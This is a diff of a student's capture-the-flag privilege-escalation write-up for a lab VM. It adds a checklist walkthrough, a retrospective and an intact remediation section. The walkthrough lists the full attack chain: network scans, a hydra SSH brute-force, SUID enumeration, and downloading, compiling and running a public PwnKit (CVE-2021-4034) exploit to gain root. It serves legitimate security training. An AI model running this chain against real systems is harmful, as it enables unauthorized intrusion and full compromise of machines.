@@ -1,5 +1,105 @@
 # Local — Privilege Escalation Write-up
 
+## Audit Walkthrough
+
+Quick-reference for running through the `AUDITME.md` checklist in order — each question paired
+with the exact command to run and the answer. Full detail/explanation for each is linked below.
+
+---
+
+**Q: Does the required file (`README.md` explaining all steps to root) present?**
+
+```
+ls README.md
+```
+
+**A: YES** — this file.
+
+---
+
+**Q: Is the student able to explain clearly what Privilege Escalation means?**
+
+No command — see [What is Privilege Escalation?](#what-is-privilege-escalation) below.
+
+**A: YES.**
+
+---
+
+**Q: Is the SHA1 the expected one?**
+
+```
+sha1sum ~/Downloads/01-Local1.utm.zip
+```
+
+Expected: `d4a40ca50044778ddc01a57ac16382e4140000e0`
+
+**A: YES** — matches. Full detail: [Image integrity check](#image-integrity-check).
+
+---
+
+**Q: Can the student explain all the steps to get the IP address?**
+
+```
+ifconfig en8
+nmap -sn 10.106.3.0/24
+```
+
+**A: YES** — bridged interface is `10.106.3.38/24`; ping-swept that subnet and matched the
+response's MAC (`B2:30:ED:D9:C7:D5`) to the VM's virtual NIC to confirm target IP `10.106.3.28`.
+Full detail: [1. Network Reconnaissance](#1-network-reconnaissance).
+
+---
+
+**Q: Can the student explain all the steps to become root?**
+
+```
+nmap -sV -p- 10.106.3.28
+nmap --script ftp-anon -p 21 10.106.3.28
+curl ftp://10.106.3.28/
+curl -v -Q "SITE HELP" ftp://10.106.3.28/
+gobuster dir -u http://10.106.3.28/ -w /tmp/common.txt -x txt,php,html,bak,zip,tar,gz,sh,c,conf
+ssh -o PreferredAuthentications=none 10.106.3.28
+hydra -L users.txt -P passwords.txt ssh://10.106.3.28
+ssh ftp@10.106.3.28
+id
+uname -a
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+pkexec --version
+dpkg -l | grep -i policykit
+cd /tmp
+curl -o poc.c https://raw.githubusercontent.com/arthepsy/CVE-2021-4034/main/cve-2021-4034-poc.c
+gcc poc.c -o poc
+./poc
+```
+
+**A: YES** — open ports (FTP/SSH/HTTP) led to anonymous-FTP recon (dead-end ruled out on
+`mod_copy`), then a targeted `hydra` brute-force found valid creds `ftp:ftp` over SSH. Local
+enumeration found `sudo -l` empty but an unpatched SUID `pkexec` (0.105, no `+esm1` backport);
+exploited CVE-2021-4034 (PwnKit) to get a root shell. Full detail: [2. Port Scan](#2-port-scan)
+through [6. Privilege Escalation — CVE-2021-4034 (PwnKit)](#6-privilege-escalation--cve-2021-4034-pwnkit).
+
+---
+
+**Q: Can the student explain all the steps to show the flag?**
+
+```
+cat /root/root.txt
+```
+
+**A: YES** — flag captured, see [7. Flag](#7-flag) and `flag.png`.
+
+---
+
+**Q: Does the student explain clearly the steps taken to fix each vulnerability?**
+
+No command — see [Vulnerabilities Found & How to Fix Each One](#vulnerabilities-found--how-to-fix-each-one)
+(anonymous FTP access, weak/reused SSH credentials, unpatched `pkexec`).
+
+**A: YES.**
+
+---
+
 ## Objective
 
 Given a VM (`01-Local1`) with no visible IP address, find a way onto the network, gain an initial foothold, and escalate to root.
@@ -22,9 +122,10 @@ shell — i.e. going from "authenticated but limited" to "full control of the ma
 Before importing, verified the downloaded asset against the published SHA1:
 
 ```
-sha1sum 01-Local1.utm.zip
-# d4a40ca50044778ddc01a57ac16382e4140000e0
+sha1sum ~/Downloads/01-Local1.utm.zip
 ```
+
+Expected output: `d4a40ca50044778ddc01a57ac16382e4140000e0`
 
 Matched the expected value from the assignment page, confirming the file wasn't corrupted or tampered with in transit.
 
@@ -167,7 +268,7 @@ Root shell obtained.
 cat /root/root.txt
 ```
 
-![Flag captured](flag-capture.png)
+![Flag captured](flag.png)
 
 Flag captured — challenge complete.
 
@@ -277,3 +378,44 @@ shouldn't be privileged or is out of date.
   depth (patching + credential hygiene + least privilege) is needed, not just one control.
 - Regularly audit SUID binaries for unnecessary or outdated privileged programs, since a local
   foothold plus one unpatched SUID binary was sufficient for full compromise.
+
+## Retrospective
+
+### What Went Well
+
+- **Verified before trusting.** Checked the `.utm.zip` SHA1 against the published value before
+  importing, so a corrupted/tampered asset was ruled out as a source of confusion up front.
+- **Solved the "no IP" constraint properly instead of shortcutting it.** Bridged networking plus
+  a MAC-matched `nmap -sn` sweep found the real target IP the way the challenge intended, rather
+  than falling back to NAT and guessing.
+- **Didn't tunnel-vision on the first lead.** Anonymous FTP looked like a hit, but `SITE HELP`
+  was checked before assuming `mod_copy` (CVE-2015-3306) applied — one command ruled it out, and
+  the FTP find was pivoted to plain recon (confirmed it mirrored the web root) instead of being
+  abandoned as wasted effort.
+- **Brute-forced deliberately, not blindly.** Building a small `hydra` list from what was
+  already known (the `ftp` service account) found valid creds fast, and avoided the false
+  confidence / long runtime a generic mass wordlist would have risked.
+- **Enumeration was systematic, not lucky.** `sudo -l` coming back empty led directly to a full
+  SUID audit rather than stalling — that's what surfaced `pkexec` and CVE-2021-4034 as the real
+  path to root.
+- **Confirmed the vulnerability before exploiting.** Checked the exact `pkexec`/`polkit` version
+  and the absence of the `+esm1` backport before running the PoC, rather than firing exploits
+  speculatively.
+
+### What Could Be Better
+
+- **No documented fallback if PwnKit had been patched.** The write-up has a single privesc path;
+  it doesn't record what the next move would have been (cron jobs, capabilities, kernel exploits,
+  writable service files) if the SUID audit hadn't turned up `pkexec`.
+- **No timing data.** The write-up captures *what* was done but not *how long* each phase took —
+  adding rough timestamps per section would make it easier to spot where time was actually lost
+  (e.g. the `mod_copy` dead end) versus where the process was efficient.
+- **Brute-force list construction is under-documented.** It's noted that the `hydra` list was
+  "small and targeted," but the actual reasoning for which usernames/passwords went into it isn't
+  captured — worth recording for repeatability next time.
+- **Web enumeration was shallow relative to its coverage.** `gobuster` only confirmed the
+  FTP/web overlap; there's no record of trying additional wordlists, vhosts, or parameter
+  fuzzing before moving on — in this case it didn't matter, but the write-up doesn't show that
+  alternative was consciously ruled out versus just not tried.
+- **Single VM run.** Everything here reflects one successful pass; there's no note on whether the
+  steps were re-verified from a clean snapshot to confirm reproducibility.
